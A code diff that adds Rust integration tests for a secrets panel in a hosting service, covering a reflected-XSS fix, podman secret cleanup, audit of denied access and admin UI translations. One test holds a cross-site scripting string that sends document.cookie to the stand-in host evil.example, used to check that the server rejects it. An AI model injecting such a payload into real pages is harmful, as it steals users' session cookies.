@@ -7734,6 +7734,123 @@ async fn ac88_admin_visibility_metadata_and_delete_only() {
         "admin delete audited source=admin: {page}");
 }
 
+// ---------- E5 review round 1 (PR #84 REQUEST_CHANGES fixes) ----------
+// Appended only. Pins for: HIGH-1 (fill param XSS), MED-1 (podman secret rm
+// on app delete / convert-to-static), LOW-2 (secret_access_denied audit),
+// MED-g1/LOW-g5 (max_secrets + i18n in the served admin UI).
+
+/// HIGH-1 pin: GET /panel/secrets?fill=<hostile> is refused 400 and never
+/// reflects the payload; a valid name is served as-is.
+#[tokio::test]
+async fn ac74b_fill_param_reflected_xss_rejected() {
+    let i = start_secrets_instance("e5-ac74b", false, false).await;
+    let hostile = "X\";fetch('https://evil.example/'+document.cookie);//";
+    let res = i.admin("GET", &format!("/panel/secrets?fill={}", urlencode(hostile))).await.send().await.unwrap();
+    assert_eq!(res.status(), 400, "hostile fill param refused: {res:?}");
+    let body = res.text().await.unwrap();
+    assert!(!body.contains("fetch('https://evil.example"), "payload reflected: {body}");
+    // a valid name is accepted and served into the (validated) placeholder
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "XSS_KEY" })).await;
+    let res = i.admin("GET", "/panel/secrets?fill=XSS_KEY").await.send().await.unwrap();
+    assert_eq!(res.status(), 200, "valid fill served: {res:?}");
+    let body = res.text().await.unwrap();
+    assert!(body.contains("\"XSS_KEY\""), "validated fill embedded: {body}");
+}
+
+
+/// MED-1 pin: on app delete AND on app->static conversion, the podman
+/// secrets of the app's grants are removed (`secret rm oi-sec-...` in the
+/// SSH command log) — no orphaned cleartext secrets on the VPS.
+#[tokio::test]
+async fn ac82b_podman_secret_rm_on_app_delete_and_convert() {
+    if !e2e_ssh_gate_strict("ac82b_podman_secret_rm_on_app_delete_and_convert") { return; }
+    let i = start_secrets_instance("e5-ac82b", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "rm-app").await;
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "RM_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "RM_KEY", "site": "rm-app" })).await;
+    assert!(!mcp_is_error(&v));
+    // delete the app -> podman secret must be rm'd
+    let v = mcp_tool(&i, &i.admin_token, "delete_site", serde_json::json!({ "name": "rm-app" })).await;
+    assert!(!mcp_is_error(&v));
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    assert!(argv.contains("secret rm oi-sec-"), "MED-1: podman secret removed on app delete:\n{argv}");
+    // convert-to-static path: second app + grant, then convert
+    mcp_create_app(&i, &i.admin_token, "cv-app").await;
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "CV_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "CV_KEY", "site": "cv-app" })).await;
+    assert!(!mcp_is_error(&v));
+    let v = mcp_tool(&i, &i.admin_token, "convert_site", serde_json::json!({
+        "name": "cv-app", "kind": "static", "html": "<h1>static now</h1>"
+    })).await;
+    assert!(!mcp_is_error(&v), "convert: {}", mcp_text(&v));
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    assert!(argv.matches("secret rm oi-sec-").count() >= 2, "MED-1: podman secret removed on convert too:\n{argv}");
+    // the grants are gone from the store, the secrets survive
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    for s in list["secrets"].as_array().unwrap() {
+        assert_eq!(s["grants"].as_array().unwrap().len(), 0, "grants revoked: {s}");
+    }
+}
+
+/// LOW-2 pin: a cross-owner probe on the owner-scoped routes emits
+/// secret_access_denied (ring + log), 403 for an admin.
+#[tokio::test]
+async fn ac88b_cross_owner_probe_audited_secret_access_denied() {
+    let i = start_secrets_instance("e5-ac88b", false, false).await;
+    let (_n, _pw, _ck) = invited_user(&i, "ned", "ned@example.test").await;
+    let res = i.admin("POST", "/users/ned/tokens").await
+        .json(&serde_json::json!({ "name": "ned-agent" })).send().await.unwrap();
+    let ned_tok = res.json::<Value>().await.unwrap()["token"].as_str().unwrap().to_string();
+    let v = mcp_tool(&i, &ned_tok, "create_secret", serde_json::json!({
+        "name": "NED_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    assert!(!mcp_is_error(&v));
+    // admin probes ned's secret through an owner-scoped route (rotate is
+    // reachable with a Bearer, unlike the panel-only fill) -> 403 + audit
+    let res = i.admin("POST", "/secrets/NED_KEY/rotate").await.send().await.unwrap();
+    assert_eq!(res.status(), 403, "cross-owner admin probe refused: {res:?}");
+    let res = i.admin("GET", "/admin/audit?type=secret_access_denied").await.send().await.unwrap();
+    let page: Value = res.json().await.unwrap();
+    assert!(page["events"].as_array().unwrap().iter().any(|e| e["target"] == "ned/NED_KEY" && e["actor"] == "admin"),
+        "LOW-2: secret_access_denied in the ring: {page}");
+    let log = std::fs::read_to_string(i.dir.join("stdout.log")).unwrap();
+    assert!(log.contains("[audit] secret_access_denied actor=admin target=ned/NED_KEY"), "LOW-2: audit line: {log}");
+}
+
+/// MED-g1 + LOW-g5 pin: the served admin panel exposes max_secrets (column,
+/// input, PUT/POST bodies), the "coming soon" secrets bullet is a real link
+/// to /panel/secrets, i18n-c.js carries exactly one I18N_C22 with the new
+/// keys, and the secrets page loads the i18n scripts + uses data-i18n.
+#[tokio::test]
+async fn ac84b_admin_ui_exposes_max_secrets_and_secrets_page_i18n() {
+    let i = start_secrets_instance("e5-ac84b", false, false).await;
+    let res = i.admin("GET", "/panel").await.send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    let html = res.text().await.unwrap();
+    assert!(html.contains("max_secrets"), "MED-g1: max_secrets in the served panel JS (PUT/POST bodies + column)");
+    assert!(html.contains("pf-secrets"), "MED-g1: pf-secrets input served");
+    assert!(html.contains("col_secrets"), "MED-g1: profiles column header key served");
+    assert!(html.contains("href=\"/panel/secrets\""), "LOW-g5: coming-soon secrets bullet is now a real link");
+    // i18n block: exactly one I18N_C22, with the new keys (conf_lint ratchet)
+    let res = i.req("GET", "/i18n-c.js").await.send().await.unwrap();
+    let js = res.text().await.unwrap();
+    assert_eq!(js.matches("const I18N_C22").count(), 1, "exactly one I18N_C22 block");
+    assert!(js.contains("col_secrets:") && js.contains("secrets_panel_link:"), "I18N_C22 keys present");
+    // the secrets page itself: i18n scripts + data-i18n wiring
+    let res = i.admin("GET", "/panel/secrets").await.send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    let page = res.text().await.unwrap();
+    assert!(page.contains("/i18n-a.js") && page.contains("/i18n-c.js"), "LOW-g5: secrets page loads the i18n files");
+    assert!(page.contains("data-i18n="), "LOW-g5: secrets page uses data-i18n");
+    assert!(page.contains("applyI18n()"), "LOW-g5: translations applied on load");
+}
+
+
 // Blocking runs execute with E2E_REQUIRE_SSH=1: a missing sshd is then a
 // HARD FAILURE (panic), never a silent pass. Without it, skips are recorded
 // in the registry and reported by the end-of-run census (count + names).
